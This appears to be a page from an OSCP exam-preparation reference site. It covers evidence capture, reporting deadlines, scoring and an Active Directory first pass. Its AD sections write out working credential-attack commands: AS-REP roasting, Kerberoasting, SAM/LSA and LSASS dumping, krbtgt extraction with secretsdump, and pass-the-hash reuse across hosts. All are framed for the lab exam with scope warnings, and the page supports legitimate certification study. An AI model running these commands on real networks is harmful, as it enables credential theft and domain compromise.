+<p class="note"><strong>Tooling:</strong> capture notes in Obsidian or CherryTree as you go; <a href="https://docs.sysreptor.com/">Sysreptor</a> (self-hosted) ships an OSCP template that turns notes straight into the OffSec-format PDF. Writing each step live — command, screenshot, result — is far cheaper than reconstructing inside the 24-hour report window. Enumeration goes in by drag and drop: SysReptor project → <strong>Plugins → AutoRecon / Nmap import</strong>, drop <code>_sysreptor*.json</code> or Nmap XML (fallback <code>sysreptor-push</code>; <a href="field-reporting.html#import-enumeration-into-sysreptor">how it works</a>).</p>
+
+<h2 id="loot">Targeted handoff before you leave</h2>
+<p class="note"><strong>Start with the next assigned objective.</strong> Identify the credential, configuration, route, or privilege needed to reach it, then inspect that lead on the target. Download an exam-environment file or source only when necessary to compromise an assigned machine, and delete the local copy after that objective. A revert removes target-side changes; record the exact lead and proof first, then <a href="tools.html#remediation">undo and log your state changes</a>. A broad dump is not a default step.</p>
+<p class="command-context">Target · Windows CMD · identify a specific lead</p>
+<pre><button class="copy" type="button">copy</button><code>whoami /all
+net use
+dir C:\Users</code></pre>
+<p class="note">Follow a justified application, share, or account path before collecting it.</p>
+<p class="command-context">Target · Linux shell · identify a specific lead</p>
+<pre><button class="copy" type="button">copy</button><code>id
+mount | head
+ls -la /opt /var/www /home 2&gt;/dev/null
+# Follow a justified app config, key, ticket, or privileged consumer.</code></pre>
+<p class="note">Need a targeted extraction? With an admin credential, use the <a href="nxc-modules.html#dump-ladder">NetExec dump ladder</a> from Kali. With only a shell, open <a href="privesc.html#windows-privilege-escalation-mimikatz">Windows credential routes</a>, <a href="privesc.html#linux-privilege-escalation-credential-hunting">Linux credential routes</a>, and <a href="transfers.html">file movement</a> for prerequisites and handling. Keep Kali, target-shell, and tool-console commands in their own contexts.</p>
+
+<h2 id="ad">Active Directory</h2>
+<p class="note"><strong>AD first pass:</strong> use the supplied identity to record DC/domain context, enumerate assigned hosts and directory objects, request roasting data, inspect AD CS and import a scoped BloodHound collection. Check every output artifact before selecting a path. <a href="field-duress-card.html">Duress checklist</a> · <a href="field-ad-methodology.html">AD gates and fallbacks</a>.</p>
+<p class="command-context">Kali · Bash · scoped AD first-pass examples; verify the DC FQDN, realm and fresh output directory first</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$DC" -u "$U" -p "$P" --users --groups --pass-pol
+nxc ldap "$DC" -u "$U" -p "$P" --asreproast asrep.txt --kerberoasting kerb.txt
+certipy-ad find -u "$U@$DOM" -p "$P" -dc-ip "$DC" -vulnerable -stdout
+bloodhound-ce-python -d "$DOM" -u "$U" -p "$P" -dc "$KDC" -ns "$DC" -c DCOnly --zip</code></pre>
+<p class="note"><strong>After the first pass:</strong> a cracked password, admin label, stored secret or graph edge is a lead. Map its owning identity, exact host/service and prerequisites before one manual validation or collection step. An empty BloodHound path calls for collection/import/query checks and an independent observed lead; it does not establish a credential-reuse domain. <a href="field-ad-manual.html">Manual follow-up commands</a> · <a href="nxc-modules.html">NetExec reference</a>.</p>
+
+
+
+
+
+
+
+
+
+<section id="ad-exam-sequence"><h3>Supplied identity → observed route → one useful transition</h3><ol>
+<li><a href="ad-creds-card.html#start">Confirm names, realm, route and measured time; validate the supplied pair</a>. Keep file-versus-literal parsing and cumulative failures in the input contract.</li>
+<li>Read domain policy, descriptions, relevant shares and directory relationships. Start with <a href="ad.html#ad-collection">directory collection</a>; a DC-only graph does not measure host sessions or every local right.</li>
+<li>Choose an evidenced capability: readable configuration, a selected SPN, an ACL edge, an allowed managed-secret read, or a service accepting the identity. Use <a href="credential-workflows.html#source-choice">the source chooser</a> before a dump. Replication rights, local administrator access, backup reads and snapshot creation are separate prerequisites.</li>
+<li>After each transition, identify the effective actor, inspect the <a href="pivot-card.html#through">route to the next service</a>, and <a href="credential-workflows.html#objective-recheck">recheck the remaining objective</a>. Capture each host’s own proof and preserve the credential/route handoff.</li></ol></section><details class="recipe-variants" id="ad-older-command-menu" data-content-status="historical" data-current-route="exam.html#ad-exam-sequence" data-correction="These independent examples are not a sequence to run together. Do not roast broadly, collect several stores, request krbtgt material or test a range without an evidenced objective and the required rights."><summary>Earlier reference — read the correction first</summary><div class="variant-body"><p class="note"><strong>Historical reference.</strong> These independent examples are not a sequence to run together. Do not roast broadly, collect several stores, request krbtgt material or test a range without an evidenced objective and the required rights. <a href="exam.html#ad-exam-sequence">Use the current procedure</a>.</p>
+<p class="command-context">Kali · Bash · assumed-breach credential</p>
+<pre><button class="copy" type="button">copy</button><code>date -u                                            # compare with measured DC time
+sudo ntpdate "$DC"                                # only if DC serves NTP; package: ntpsec-ntpdate
+nxc smb "$DC" --generate-hosts-file hosts
+nxc ldap "$DC" -u "$U" -p "$P" --asreproast asrep.txt
+nxc ldap "$DC" -u "$U" -p "$P" --kerberoasting kerb.txt
+nxc ldap "$DC" -u "$U" -p "$P" --bloodhound --collection DCOnly --dns-server "$DC"</code></pre>
+<pre><button class="copy" type="button">copy</button><code># Extract only when the next assigned objective needs it. NetExec first:
+nxc smb "$TGT" -u "$U" -p "$P" --sam --lsa            # local hashes, where (Pwn3d!)
+nxc smb "$TGT" -u "$U" -p "$P" -M lsassy              # live logons, where admin
+nxc smb "$DC"  -u "$U" -p "$P" --ntds --user krbtgt   # only with replication rights
+nxc smb "$RANGE" -u Administrator -H "$NTHASH" --local-auth   # reuse check
+# Interactive shell / fallback dumper
+impacket-wmiexec dom/$U:$P@$TGT
+nxc smb "$TGT" -u "$U" -p "$P" --sam --lsa            # local, where admin
+impacket-secretsdump -just-dc-user krbtgt "$DOM/$U:$P@$DC"   # only if needed; replication rights</code></pre>
+<p class="note"><code>--generate-krb5-file</code> configures realm/KDC lookup; it does not correct clock skew. For <code>KRB_AP_ERR_SKEW</code>, measure the difference and correct local time or apply a measured, process-local offset. → full: <a href="ad.html#ad-assumed-breach">Assumed-breach start</a> · <a href="ad.html">AD playbook</a> · <a href="ad.html#active-directory-lateral-movement">Lateral movement</a> · <a href="ad.html#active-directory-tickets">Tickets</a></p>
+
+</div></details>
+<details class="recipe-variants" id="coverage-check" data-topic-aliases="OSCP completeness readiness rehearsal coverage practice exam"><summary>Coverage check · rehearse the complete path</summary><div class="variant-body"><p>Use this after a practice attempt. Mark an area complete only when your evidence and notes reproduce the result from a clean state. A visible page, successful tool exit or checklist tick does not establish mastery.</p><div class="table-wrap"><table><caption>Completeness means a demonstrated handoff</caption><thead><tr><th>Practice area</th><th>Completion check</th></tr></thead><tbody><tr><td><a href="enumeration.html#first-pass-standalone">Standalone first pass</a></td><td>TCP/UDP and service coverage, names/vhosts and readable data before one justified foothold.</td></tr><tr><td><a href="web-manual.html#nav-build-one-baseline-per-operation">Manual web and database</a></td><td>Reproduce a request, vary one input, bind the result to the application/database actor; retain upload, path, command and manual SQL routes.</td></tr><tr><td><a href="script-workflows.html#runtime-contract">Exploit review and repair</a></td><td>Match target build, runtime, architecture and input contract; distinguish local parser/build failures from a rejected exploit.</td></tr><tr><td><a href="lpe-card.html#linux-enum">Linux and Windows privilege</a></td><td>Measure effective rights and the privileged consumer; prove an operation and retain the original service/task/file state. Windows route: lpe-card.html#win-enum.</td></tr><tr><td><a href="exam.html#ad-exam-sequence">AD supplied identity</a></td><td>Map directory and reachable host rights; validate one graph edge and re-enumerate affected access after a new identity.</td></tr><tr><td><a href="credential-workflows.html#source-choice">Credential sources and formats</a></td><td>Choose existing artifacts or a rights-specific collection; distinguish account passwords, keys, vault unlocks, tickets and hash formats.</td></tr><tr><td><a href="pivot-card.html#through">Internal networks and pivots</a></td><td>Prove the selected hop and service transport, then DNS/SPN/time and the return path; record each boundary separately.</td></tr><tr><td><a href="reporting.html#exam-submission-handoff">Interactive proof and report</a></td><td>Capture the original proof with host identity/IP, record submission, and finish a reproducible report and verified archive.</td></tr><tr><td><a href="oscp-crosswalk.html#exam-mode-coverage">Course depth and tool restrictions</a></td><td>Client-side delivery, AV diagnosis, exploit repair and broader syllabus context remain accessible; course coverage is not exam permission.</td></tr></tbody></table></div><p>For a stuck branch, record the last proven fact, one next discriminating check and a time to reassess. Preserve partial progress before switching targets. Reserve time for rest and evidence review; no fixed box order fits every attempt.</p></div></details>
+<p class="note"><strong>Report deadline:</strong> the 24-hour upload window starts at your <em>scheduled</em> exam end, even if you finish early. Record that time and the deadline before reporting. <a href="field-reporting-checklist.html">Submission checklist</a> · <a href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide">Current Exam Guide</a>.</p>
+<h2 id="facts">Exam facts</h2>
+<div class="cards">
+  <div class="card"><h3>Time</h3><p>23 hours 45 minutes of active testing.</p></div>
+  <div class="card"><h3>Points</h3><p class="note" id="current-exam-scoring"><strong>Checked 1 December 2026:</strong> three 20-point standalone targets and one 40-point AD set remain the published structure. For exams starting before 1 December 2026 at 08:00 GMT, the passing mark is 70 raw points. For exams starting at or after that time, OffSec uses equated scaled scoring: 400 on a 100–500 scale; the raw-point equivalent varies by exam set. Complete and document as many objectives as possible. <a href="https://help.offsec.com/hc/en-us/articles/54589877508884-OSCP-Equated-Scaled-Scoring-FAQ">OffSec scoring FAQ</a> · <a href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide">Exam Guide</a>.</p><p class="note" id="unverified-scoring-reference">The December scoring change is now confirmed by the <a href="https://help.offsec.com/hc/en-us/articles/54589877508884-OSCP-Equated-Scaled-Scoring-FAQ">official FAQ</a>; use the start time of your attempt to select the rule.</p></div>
+  <div class="card"><h3>Reverts</h3><p>24 reverts, resettable once. A revert removes your changes to that machine.</p></div>
+</div>
+<div class="callout"><strong>Report &amp; submission — points are lost here, not earned:</strong> full marks need an <em>interactive</em> shell as root / SYSTEM / local admin — a web shell or a single returned command result does not count. Standalones score 10 (initial) + 10 (privesc); the AD set is 10 / 10 / 20 across its three hosts, so <strong>document machines in the order you want them graded.</strong> Export to PDF, compress to a password-free <code>.7z</code> named <code>OSCP-OS-XXXXX-Exam-Report.7z</code> (≤200 MB), upload to upload.offsec.com inside the 24-hour report window, verify the MD5, click <strong>Submit File</strong>, then check and retain the immediate receipt email.</div>
+<div class="callout"><strong>Time budget and useful rechecks:</strong> starting AD early and rotating after an unproductive attempt are planning options. A 1.5–2 hour foothold window is a heuristic; adjust it to evidence and remaining objectives. After a new credential, group, ticket or route, recheck the specific access that changed. Recollect the graph only when new relationships or stale data justify it; repeating every protocol sweep consumes time and can repeat authentication attempts.</div>
+
+<h2 id="deeper">Go deeper</h2>
+<p class="section-kicker">This card is a launchpad, not a replacement</p>
+<div class="state-grid" aria-label="Full reference pages">
+  <a class="state-card" href="field-decision-workbook.html"><b>Evidence to decision</b><span>Run health, command results, leads, credentials, network retries and proof.</span></a>
+  <a class="state-card" href="cheatsheet.html"><b>Checklist</b><span>Phase-ordered, tickable, exam boundaries inline.</span></a>
+  <a class="state-card" href="enumeration.html"><b>Enumeration</b><span>Route from your current state; context resets.</span></a>
+  <a class="state-card" href="services.html"><b>Services</b><span>Per-port playbooks, NetExec-first.</span></a>
+  <a class="state-card" href="tools.html"><b>Commands</b><span>The full searchable reference.</span></a>
+  <a class="state-card" href="web.html"><b>Web / API</b><span>Manual injection and capability decision paths.</span></a>
+  <a class="state-card" href="ad.html"><b>Active Directory</b><span>Roasting, ACLs, tickets, AD CS, trusts.</span></a>
+  <a class="state-card" href="transfers.html"><b>File movement</b><span>Situation picker and failure routing.</span></a>
+  <a class="state-card" href="chains.html"><b>Chaining</b><span>Turn one finding into the next capability.</span></a>
+  <a class="state-card" href="tracker.html"><b>Tracker</b><span>Score board and per-host notes.</span></a>
+  <a class="state-card" href="lpe-card.html"><b>LPE quick card</b><span>Common Linux/Windows escalations: signal → exploit.</span></a>
+  <a class="state-card" href="tool-sources.html"><b>Tool sources &amp; build</b><span>Where to get and how to build every tool and exploit.</span></a>
+  <a class="state-card" href="report-builder.html"><b>Report builder</b><span>Offline report generator, log and completeness check.</span></a>
+  <a class="state-card" href="field-reporting.html"><b>Evidence &amp; submission</b><span>Logs, screenshot naming, checker, package, backup.</span></a>
+  <a class="state-card" href="field-autorecon.html"><b>AutoRecon</b><span><code>autorecon-exam --udp IP</code>; plugins, gaps, SNMP walks.</span></a>
+  <a class="state-card" href="field-bloodhound.html"><b>BloodHound CE</b><span>GUI with SharpHound / NetExec collection.</span></a>
+  <a class="state-card" href="field-fallbacks.html"><b>Exam-day fallbacks</b><span>What to use when the primary route fails.</span></a>
+</div>
+
+<details class="page-information" data-layout-ui=""><summary>Page information &amp; tool review</summary><div class="page-help-body"><div class="maturity-banner" role="note" data-maturity="REFERENCE" aria-label="Page maturity: REFERENCE. Original OSCP page: legality + internal-consistency + primary-source reviewed (verification-report.md 2026-10-04). — Not lab-executed. Not independently accuracy-reviewed for correctness; not proven against a real or exam-like target." style="margin:.4rem 0 1.1rem;display:flex;gap:.5rem;align-items:baseline;flex-wrap:wrap"><span class="study-badge">Maturity: REFERENCE</span><span class="maturity-basis" style="font-size:.8rem;color:var(--dim)">Original OSCP page: legality + internal-consistency + primary-source reviewed (verification-report.md 2026-10-04). — Not lab-executed. Not independently accuracy-reviewed for correctness; not proven against a real or exam-like target.</span></div>
+<p class="oscp-safety-inline" role="note"><strong>OSCP tool check:</strong> Before using any command, classify the <em>specific function</em> against current OffSec restrictions. Spoofing, poisoning, automated exploitation and AI assistance are not exam-permitted; tool names alone are not approvals. <a href="oscp-tool-safety.html?study=pen200">OSCP tool safety &amp; correctness matrix</a> · <a href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide">Official guide</a>.</p>
+</div></details><div class="foot">A condensed index of the reference; every block links to its full section. Commands are templates—replace placeholders and confirm the installed tool version. OSCP policy is set by the current OffSec Exam Guide, not this page.</div>
+</main>
+<script src="resilience.js"></script><script src="storage.js"></script>
+<script src="scope.js"></script>
+<script src="reference.js"></script>
+<a class="back-top" href="#main-content" aria-label="Back to page start">↑ Page start</a>
+<script src="sitemap.js"></script>
+
+<script src="study-registry.js"></script><script src="study-core.js"></script><script src="study-modes.js"></script><script src="study-index.js"></script><script src="navigation.js"></script><script src="interface-enhancements.js"></script><script src="study-progress.js"></script>
+<script src="copy.js"></script>
+<script src="fill.js"></script>
+<script src="codeface.js"></script>
+</body></html>
